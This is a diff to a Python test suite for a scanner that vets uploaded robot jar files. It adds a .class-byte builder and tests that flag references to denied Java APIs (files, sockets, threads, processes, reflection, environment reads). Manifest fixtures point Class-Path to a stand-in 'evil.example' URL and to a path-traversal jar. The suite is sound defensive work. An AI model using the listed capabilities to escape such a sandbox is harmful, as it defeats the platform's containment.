@@ -1,4 +1,5 @@
 import io
+import struct
 import zipfile
 from pathlib import Path
 
@@ -40,6 +41,86 @@ def _benign_class_and_props():
 
 def _file_storage(data, filename='robot.jar'):
     return FileStorage(stream=io.BytesIO(data), filename=filename)
+
+
+def _class_bytes(name='fixtures/Evil', class_refs=(), members=(),
+                 method_types=(), declared_fields=(),
+                 declared_methods=()):
+    """Minimal .class file bytes referencing exactly what's asked.
+
+    members are (owner, name, descriptor) method refs; class_refs are
+    Class constants (array spellings like '[Ljava/lang/Thread;' work);
+    method_types are MethodType descriptors; declared_fields are
+    field descriptors; declared_methods are (name, descriptor).
+    The class extends java/lang/Object and declares nothing else, so
+    a jar carrying it next to the benign robot isolates the scanner
+    rule under test.
+    """
+    pool = []  # constant-pool entries as bytes, index = position + 1
+    indices = {}
+
+    def add(key, entry):
+        if key not in indices:
+            pool.append(entry)
+            indices[key] = len(pool)
+        return indices[key]
+
+    def utf8(text):
+        encoded = text.encode('utf-8')
+        return add(('utf8', text),
+                   b'\x01' + struct.pack('>H', len(encoded)) + encoded)
+
+    def class_ref(class_name):
+        return add(('class', class_name),
+                   b'\x07' + struct.pack('>H', utf8(class_name)))
+
+    this_class = class_ref(name)
+    super_class = class_ref('java/lang/Object')
+    for ref in class_refs:
+        class_ref(ref)
+    for owner, member, descriptor in members:
+        owner_index = class_ref(owner)
+        nt_index = add(
+            ('nt', member, descriptor),
+            b'\x0c' + struct.pack('>HH', utf8(member), utf8(descriptor)))
+        add(('ref', owner, member, descriptor),
+            b'\x0a' + struct.pack('>HH', owner_index, nt_index))
+    for descriptor in method_types:
+        add(('methodtype', descriptor),
+            b'\x10' + struct.pack('>H', utf8(descriptor)))
+    field_entries = [
+        struct.pack('>HHHH', 0x0002, utf8(f'f{i}'), utf8(descriptor), 0)
+        for i, descriptor in enumerate(declared_fields)
+    ]
+    method_entries = [
+        struct.pack('>HHHH', 0x0002, utf8(member), utf8(descriptor), 0)
+        for member, descriptor in declared_methods
+    ]
+    return b''.join([
+        b'\xca\xfe\xba\xbe',
+        struct.pack('>HHH', 0, 65, len(pool) + 1),
+        *pool,
+        struct.pack('>HHH', 0x0021, this_class, super_class),
+        struct.pack('>H', 0),  # interfaces
+        struct.pack('>H', len(field_entries)), *field_entries,
+        struct.pack('>H', len(method_entries)), *method_entries,
+        struct.pack('>H', 0),  # attributes
+    ])
+
+
+def _jar_with_evil(evil_class_bytes, extra_entries=()):
+    """Benign robot jar plus one extra class entry (and extras)."""
+    cls, props = _benign_class_and_props()
+    return _build_jar([
+        ('fixtures/BenignUtilRobot.class', cls),
+        ('fixtures/BenignUtilRobot.properties', props),
+        ('fixtures/Evil.class', evil_class_bytes),
+        *extra_entries,
+    ])
+
+
+def _scan_refs(**kwargs):
+    return scan_jar_bytes(_jar_with_evil(_class_bytes(**kwargs)))
 
 
 class TestBenignJarsPass:
@@ -218,7 +299,7 @@ class TestStructuralLimits:
             ('fixtures/BenignUtilRobot.class', cls),
             ('fixtures/BenignUtilRobot.properties', props),
             ('lucasslf/Wiggins.class', cls),
-            ('lucasslf/Wiggins.properties', props),
+            ('lucasslf/Wiggins.properties', b'foo=bar\n'),
         ])
         findings = scan_jar_bytes(data)
         assert not any('shadows a JDK or engine class' in f
@@ -314,3 +395,438 @@ class TestLegacyImportEntryLimit:
             ('fixtures/BenignUtilRobot.properties', props),
         ] + [(f'fixtures/data{i}.txt', b'x') for i in range(1500)]
         assert scan_jar_bytes(_build_jar(entries)) == []
+
+
+class TestDeniedClasses:
+    """Finding 2 families: plain allowed-looking APIs that reach the
+    filesystem, network, threads, processes or reflection."""
+
+    @pytest.mark.parametrize('cls', [
+        # java/io file/fd/console/deserialization
+        'java/io/FileReader', 'java/io/FileWriter',
+        'java/io/RandomAccessFile', 'java/io/ObjectOutputStream',
+        'java/io/Console', 'java/io/FileDescriptor',
+        'java/io/FilePermission', 'java/io/ObjectStreamClass',
+        'java/io/ObjectStreamField', 'java/io/ObjectInput',
+        'java/io/ObjectOutput', 'java/io/Externalizable',
+        # other filesystem reach
+        'java/util/Formatter', 'java/util/zip/ZipFile',
+        'java/util/jar/JarFile',
+        # threads / process
+        'java/lang/Thread', 'java/lang/ThreadGroup',
+        'java/util/Timer', 'java/util/TimerTask',
+        'java/lang/Process', 'java/lang/ProcessHandle',
+        'java/lang/ProcessHandle$Info',
+        # concurrent work-starters
+        'java/util/concurrent/Executor',
+        'java/util/concurrent/ExecutorService',
+        'java/util/concurrent/Executors',
+        'java/util/concurrent/ThreadPoolExecutor',
+        'java/util/concurrent/ScheduledExecutorService',
+        'java/util/concurrent/ForkJoinPool',
+        'java/util/concurrent/ForkJoinTask',
+        'java/util/concurrent/RecursiveTask',
+        'java/util/concurrent/CompletableFuture',
+        'java/util/concurrent/FutureTask',
+        # reflection-equivalents / service loading / var handles
+        'java/util/ServiceLoader', 'java/lang/invoke/VarHandle',
+    ])
+    def test_denied_class_rejected(self, cls):
+        findings = _scan_refs(class_refs=[cls])
+        assert any(f'references {cls}' in f for f in findings), findings
+
+    @pytest.mark.parametrize('cls', [
+        'java/nio/channels/SocketChannel',
+        'java/nio/channels/DatagramChannel',
+        'java/nio/channels/AsynchronousSocketChannel',
+        'javax/net/SocketFactory',
+        'java/beans/Statement',
+        'java/beans/Expression',
+        'java/beans/XMLDecoder',
+        'java/beans/Beans',
+        'javax/script/ScriptEngineManager',
+        'javax/management/MBeanServer',
+        'java/lang/management/ManagementFactory',
+        'java/sql/DriverManager',
+        'javax/naming/InitialContext',
+        'java/rmi/registry/LocateRegistry',
+        'javax/xml/parsers/DocumentBuilderFactory',
+        'jdk/internal/misc/Unsafe',
+        'sun/misc/Unsafe',
+        'com/sun/management/HotSpotDiagnosticMXBean',
+        'lucasslf/battle_engine/BattleEngine',
+        'robocode/robotinterfaces/peer/IRobotPeer',
+    ])
+    def test_denied_prefix_rejected(self, cls):
+        findings = _scan_refs(class_refs=[cls])
+        assert any(f'references {cls}' in f for f in findings), findings
+
+    @pytest.mark.parametrize('cls', [
+        # in-memory / wrapping java/io stays allowed
+        'java/io/ByteArrayInputStream', 'java/io/ByteArrayOutputStream',
+        'java/io/StringReader', 'java/io/StringWriter',
+        'java/io/CharArrayReader', 'java/io/CharArrayWriter',
+        'java/io/BufferedReader', 'java/io/BufferedWriter',
+        'java/io/BufferedInputStream', 'java/io/BufferedOutputStream',
+        'java/io/DataInputStream', 'java/io/DataOutputStream',
+        'java/io/FilterInputStream', 'java/io/FilterOutputStream',
+        'java/io/FilterReader', 'java/io/FilterWriter',
+        'java/io/PipedInputStream', 'java/io/PipedOutputStream',
+        'java/io/PipedReader', 'java/io/PipedWriter',
+        'java/io/PushbackInputStream', 'java/io/PushbackReader',
+        'java/io/SequenceInputStream',
+        'java/io/InputStreamReader', 'java/io/OutputStreamWriter',
+        'java/io/PrintStream', 'java/io/PrintWriter',
+        'java/io/Serializable',
+        # concurrent collections/locks/atomics stay allowed
+        'java/util/concurrent/ConcurrentHashMap',
+        'java/util/concurrent/CopyOnWriteArrayList',
+        'java/util/concurrent/ArrayBlockingQueue',
+        'java/util/concurrent/CountDownLatch',
+        'java/util/concurrent/Semaphore',
+        'java/util/concurrent/locks/ReentrantLock',
+        'java/util/concurrent/atomic/AtomicInteger',
+        'java/util/concurrent/atomic/AtomicReference',
+        # property-change listener plumbing stays allowed
+        'java/beans/PropertyChangeListener',
+        'java/beans/PropertyChangeEvent',
+        'java/beans/PropertyChangeSupport',
+        'java/beans/VetoableChangeListener',
+        # benign reflect utility
+        'java/lang/reflect/Array',
+    ])
+    def test_allowed_class_passes(self, cls):
+        assert _scan_refs(class_refs=[cls]) == []
+
+
+class TestDeniedMembers:
+
+    @pytest.mark.parametrize('owner,member', [
+        ('java/lang/System', 'getenv'),
+        ('java/lang/System', 'getProperty'),
+        ('java/lang/System', 'getProperties'),
+        ('java/lang/System', 'setProperty'),
+        ('java/lang/System', 'clearProperty'),
+        ('java/lang/System', 'setProperties'),
+        ('java/lang/System', 'setOut'),
+        ('java/lang/System', 'setErr'),
+        ('java/lang/System', 'setIn'),
+        ('java/lang/System', 'gc'),
+        ('java/lang/System', 'runFinalization'),
+        ('java/lang/System', 'console'),
+        ('java/lang/System', 'inheritedChannel'),
+        ('java/lang/Class', 'getClassLoader'),
+        ('java/lang/Class', 'getDeclaredField'),
+        ('java/lang/Class', 'getDeclaredMethods'),
+        ('java/lang/Class', 'getField'),
+        ('java/lang/Class', 'getFields'),
+        ('java/lang/Class', 'getMethod'),
+        ('java/lang/Class', 'getMethods'),
+        ('java/lang/Class', 'getConstructor'),
+        ('java/lang/Class', 'getConstructors'),
+        ('java/lang/Class', 'newInstance'),
+        ('java/lang/Class', 'getProtectionDomain'),
+        ('java/lang/Thread', 'getContextClassLoader'),
+        ('java/lang/Thread', 'setContextClassLoader'),
+        ('java/lang/Runtime', 'gc'),
+        ('java/lang/Runtime', 'exit'),
+        ('robocode/RobocodeFileOutputStream', 'registerDataDirectory'),
+        # parallel streams run on the ForkJoin common pool
+        ('java/util/Collection', 'parallelStream'),
+        ('java/util/List', 'parallelStream'),
+        ('java/util/stream/Stream', 'parallel'),
+        ('java/util/stream/IntStream', 'parallel'),
+        ('java/util/Arrays', 'parallelSort'),
+        ('java/util/Arrays', 'parallelSetAll'),
+        ('java/util/Arrays', 'parallelPrefix'),
+    ])
+    def test_denied_member_rejected(self, owner, member):
+        findings = _scan_refs(members=[(owner, member, '()V')])
+        assert any(f'references {owner}.{member}' in f
+                   for f in findings), findings
+
+    def test_system_out_passes(self):
+        # Printing stays allowed: the out field and PrintStream
+        # itself are not denied.
+        assert _scan_refs(members=[
+            ('java/lang/System', 'out', 'Ljava/io/PrintStream;'),
+            ('java/io/PrintStream', 'println', '(Ljava/lang/String;)V'),
+        ]) == []
+
+    @pytest.mark.parametrize('owner,descriptor', [
+        ('java/io/PrintStream', '(Ljava/lang/String;)V'),
+        ('java/io/PrintStream', '(Ljava/lang/String;Ljava/lang/String;)V'),
+        ('java/io/PrintStream', '(Ljava/io/File;)V'),
+        ('java/io/PrintWriter', '(Ljava/lang/String;)V'),
+        ('java/io/PrintWriter',
+         '(Ljava/lang/String;Ljava/nio/charset/Charset;)V'),
+        ('java/io/PrintWriter', '(Ljava/io/File;Ljava/lang/String;)V'),
+        ('robocode/RobocodeFileOutputStream', '(Ljava/io/FileDescriptor;)V'),
+        ('robocode/RobocodeFileWriter', '(Ljava/io/FileDescriptor;)V'),
+    ])
+    def test_file_constructor_rejected_by_descriptor(self, owner, descriptor):
+        findings = _scan_refs(members=[(owner, '<init>', descriptor)])
+        assert any(f'references {owner}.<init>{descriptor}' in f
+                   for f in findings), findings
+
+    @pytest.mark.parametrize('owner,descriptor', [
+        ('java/io/PrintStream', '(Ljava/io/OutputStream;)V'),
+        ('java/io/PrintStream', '(Ljava/io/OutputStream;Z)V'),
+        ('java/io/PrintWriter', '(Ljava/io/Writer;)V'),
+        ('java/io/PrintWriter', '(Ljava/io/OutputStream;Z)V'),
+        ('robocode/RobocodeFileOutputStream', '(Ljava/lang/String;)V'),
+    ])
+    def test_stream_constructor_passes(self, owner, descriptor):
+        assert _scan_refs(members=[(owner, '<init>', descriptor)]) == []
+
+    @pytest.mark.parametrize('owner', [
+        'java/lang/invoke/MethodHandles$Lookup',
+        'java/lang/invoke/MethodHandle',
+        'java/lang/invoke/MethodType',
+    ])
+    def test_method_handle_class_alone_passes_but_call_rejected(self, owner):
+        # Lambda/string-concat bootstrap descriptors name these
+        # classes; only an explicit member call is denied.
+        assert _scan_refs(class_refs=[owner]) == []
+        findings = _scan_refs(members=[(owner, 'invoke', '()V')])
+        assert any(f'references {owner}.invoke' in f
+                   for f in findings), findings
+
+
+class TestDescriptorScanning:
+    """Denied classes named only in descriptors must still count."""
+
+    def test_name_and_type_descriptor(self):
+        # e.g. AdvancedRobot.getDataFile() returning File: the
+        # member owner is benign, the return type is not.
+        findings = _scan_refs(members=[
+            ('robocode/AdvancedRobot', 'getDataFile', '()Ljava/io/File;'),
+        ])
+        assert any('references java/io/File' in f for f in findings), findings
+
+    def test_method_type_descriptor(self):
+        findings = _scan_refs(method_types=['()Ljava/lang/Thread;'])
+        assert any('references java/lang/Thread' in f
+                   for f in findings), findings
+
+    def test_declared_field_descriptor(self):
+        findings = _scan_refs(declared_fields=['Ljava/io/FileReader;'])
+        assert any('references java/io/FileReader' in f
+                   for f in findings), findings
+
+    def test_declared_method_descriptor(self):
+        findings = _scan_refs(
+            declared_methods=[('open', '(Ljava/net/Socket;)V')])
+        assert any('references java/net/Socket' in f
+                   for f in findings), findings
+
+    def test_array_class_constant(self):
+        findings = _scan_refs(class_refs=['[Ljava/lang/Thread;'])
+        assert any('references java/lang/Thread' in f
+                   for f in findings), findings
+
+    def test_bootstrap_descriptors_pass(self):
+        # String concatenation / lambda bootstrap machinery.
+        assert _scan_refs(members=[
+            ('java/lang/invoke/StringConcatFactory',
+             'makeConcatWithConstants',
+             '(Ljava/lang/invoke/MethodHandles$Lookup;Ljava/lang/String;'
+             'Ljava/lang/invoke/MethodType;Ljava/lang/String;'
+             '[Ljava/lang/Object;)Ljava/lang/invoke/CallSite;'),
+        ]) == []
+
+
+class TestManifestClassPath:
+
+    def _jar_with_manifest(self, manifest, entry_name='META-INF/MANIFEST.MF'):
+        cls, props = _benign_class_and_props()
+        return _build_jar([
+            (entry_name, manifest),
+            ('fixtures/BenignUtilRobot.class', cls),
+            ('fixtures/BenignUtilRobot.properties', props),
+        ])
+
+    def test_class_path_main_section_rejected(self):
+        findings = scan_jar_bytes(self._jar_with_manifest(
+            b'Manifest-Version: 1.0\n'
+            b'Class-Path: https://evil.example/x.jar ../../opponent.jar\n'))
+        assert any('Class-Path' in f for f in findings), findings
+
+    def test_class_path_entry_section_rejected(self):
+        findings = scan_jar_bytes(self._jar_with_manifest(
+            b'Manifest-Version: 1.0\n'
+            b'\n'
+            b'Name: fixtures/BenignUtilRobot.class\n'
+            b'Class-Path: other.jar\n'))
+        assert any('Class-Path' in f for f in findings), findings
+
+    def test_class_path_continuation_lines_rejected(self):
+        # Continuation joins split the attribute name and value.
+        findings = scan_jar_bytes(self._jar_with_manifest(
+            b'Manifest-Version: 1.0\r\n'
+            b'Class-\r\n'
+            b' Path: https://evil.example/\r\n'
+            b' x.jar\r\n'))
+        assert any('Class-Path' in f for f in findings), findings
+
+    def test_class_path_case_insensitive(self):
+        findings = scan_jar_bytes(self._jar_with_manifest(
+            b'manifest-version: 1.0\nclass-path: other.jar\n',
+            entry_name='meta-inf/manifest.mf'))
+        assert any('Class-Path' in f for f in findings), findings
+
+    def test_benign_manifest_passes(self):
+        assert scan_jar_bytes(self._jar_with_manifest(
+            b'Manifest-Version: 1.0\n'
+            b'Created-By: test\n'
+            b'X-Custom: Class-Path: not-an-attribute\n')) == []
+
+
+class TestPropertiesParsing:
+    """Scanner and engine must read .properties identically
+    (java.util.Properties.load(InputStream) semantics)."""
+
+    def _jar_with_props(self, props, extra_entries=()):
+        cls, _props = _benign_class_and_props()
+        return _build_jar([
+            ('fixtures/BenignUtilRobot.class', cls),
+            ('fixtures/BenignUtilRobot.properties', props),
+            *extra_entries,
+        ])
+
+    def test_data_directory_declaration_counts(self):
+        # A second declaration under .data/ is still a second
+        # declaration; the engine considers every .properties.
+        findings = scan_jar_bytes(self._jar_with_props(
+            b'robot.classname=fixtures.BenignUtilRobot\n',
+            [('fixtures/BenignUtilRobot.data/x.properties',
+              b'robot.classname=fixtures.Evil\n')]))
+        assert any('exactly one .properties file' in f
+                   for f in findings), findings
+
+    def test_only_data_directory_declaration_passes(self):
+        cls, _props = _benign_class_and_props()
+        data = _build_jar([
+            ('fixtures/BenignUtilRobot.class', cls),
+            ('fixtures/BenignUtilRobot.data/x.properties',
+             b'robot.classname=fixtures.BenignUtilRobot\n'),
+        ])
+        assert scan_jar_bytes(data) == []
+
+    def test_unicode_escape_in_key(self):
+        # robot.classnam\u0065 is robot.classname to the engine.
+        assert scan_jar_bytes(self._jar_with_props(
+            b'robot.classnam\\u0065=fixtures.BenignUtilRobot\n')) == []
+
+    def test_duplicate_key_last_wins(self):
+        assert scan_jar_bytes(self._jar_with_props(
+            b'robot.classname=fixtures.NoSuchRobot\n'
+            b'robot.classname=fixtures.BenignUtilRobot\n')) == []
+        findings = scan_jar_bytes(self._jar_with_props(
+            b'robot.classname=fixtures.BenignUtilRobot\n'
+            b'robot.classname=fixtures.NoSuchRobot\n'))
+        assert any('no matching class' in f for f in findings), findings
+
+    def test_continuation_line(self):
+        assert scan_jar_bytes(self._jar_with_props(
+            b'robot.classname=fixtures.Benign\\\n'
+            b'   UtilRobot\n')) == []
+
+    def test_malformed_unicode_escape_rejected(self):
+        findings = scan_jar_bytes(self._jar_with_props(
+            b'robot.classname=fixtures.BenignUtilRobot\n'
+            b'description=bad \\u04G1 escape\n'))
+        assert any('invalid .properties file' in f
+                   for f in findings), findings
+
+    def test_malformed_unicode_escape_in_data_properties_rejected(self):
+        findings = scan_jar_bytes(self._jar_with_props(
+            b'robot.classname=fixtures.BenignUtilRobot\n',
+            [('fixtures/BenignUtilRobot.data/x.properties',
+              b'foo=\\uu0041\n')]))
+        assert any('invalid .properties file' in f
+                   for f in findings), findings
+
+    def test_iso_8859_1_bytes(self):
+        # load(InputStream) reads ISO-8859-1, not UTF-8.
+        assert scan_jar_bytes(self._jar_with_props(
+            b'robot.classname=fixtures.BenignUtilRobot\n'
+            b'robot.description=caf\xe9\n')) == []
+
+    def test_classname_java_trimmed(self):
+        # Trailing whitespace is part of the value in Properties,
+        # then the engine trims the classname; so does the scanner.
+        assert scan_jar_bytes(self._jar_with_props(
+            b'robot.classname=fixtures.BenignUtilRobot   \n')) == []
+
+    def test_comment_and_separator_forms(self):
+        assert scan_jar_bytes(self._jar_with_props(
+            b'# comment \\\n'
+            b'! another comment\n'
+            b'robot.classname : fixtures.BenignUtilRobot\n')) == []
+
+
+class TestLegacyImportWaivers:
+    """Admin legacy_import waives data-file classes/members only;
+    network, thread and reflection are never waived."""
+
+    def _scan_legacy(self, **kwargs):
+        return scan_jar_bytes(
+            _jar_with_evil(_class_bytes(**kwargs)), legacy_import=True)
+
+    @pytest.mark.parametrize('cls', [
+        'java/io/File', 'java/io/FileInputStream',
+        'java/io/FileOutputStream', 'java/io/FileReader',
+        'java/io/FileWriter', 'java/io/RandomAccessFile',
+        'java/io/ObjectInputStream', 'java/io/ObjectOutputStream',
+        'java/io/ObjectInput', 'java/io/ObjectOutput',
+        'java/util/Formatter',
+    ])
+    def test_data_file_class_waived(self, cls):
+        assert self._scan_legacy(class_refs=[cls]) == []
+        assert _scan_refs(class_refs=[cls]) != []
+
+    @pytest.mark.parametrize('owner,descriptor', [
+        ('java/io/PrintStream', '(Ljava/lang/String;)V'),
+        ('java/io/PrintWriter', '(Ljava/io/File;)V'),
+    ])
+    def test_print_file_constructor_waived(self, owner, descriptor):
+        assert self._scan_legacy(
+            members=[(owner, '<init>', descriptor)]) == []
+
+    @pytest.mark.parametrize('owner,member', [
+        ('java/lang/System', 'gc'),
+        ('java/lang/System', 'getProperty'),
+        ('java/lang/Runtime', 'gc'),
+    ])
+    def test_member_waived(self, owner, member):
+        assert self._scan_legacy(members=[(owner, member, '()V')]) == []
+        assert _scan_refs(members=[(owner, member, '()V')]) != []
+
+    @pytest.mark.parametrize('cls', [
+        'java/net/Socket',
+        'java/nio/channels/SocketChannel',
+        'java/lang/Thread',
+        'java/util/concurrent/Executors',
+        'java/lang/reflect/Method',
+        'java/beans/Statement',
+        'java/util/zip/ZipFile',
+        'java/util/jar/JarFile',
+        'java/io/Console',
+        'java/io/FileDescriptor',
+        'lucasslf/battle_engine/BattleEngine',
+    ])
+    def test_never_waived_class(self, cls):
+        assert self._scan_legacy(class_refs=[cls]) != []
+
+    @pytest.mark.parametrize('owner,member', [
+        ('java/lang/System', 'getenv'),
+        ('java/lang/System', 'setOut'),
+        ('java/lang/System', 'getProperties'),
+        ('java/lang/Class', 'forName'),
+        ('java/lang/Class', 'getDeclaredMethods'),
+        ('java/lang/Runtime', 'exit'),
+        ('robocode/RobocodeFileOutputStream', 'registerDataDirectory'),
+    ])
+    def test_never_waived_member(self, owner, member):
+        assert self._scan_legacy(members=[(owner, member, '()V')]) != []
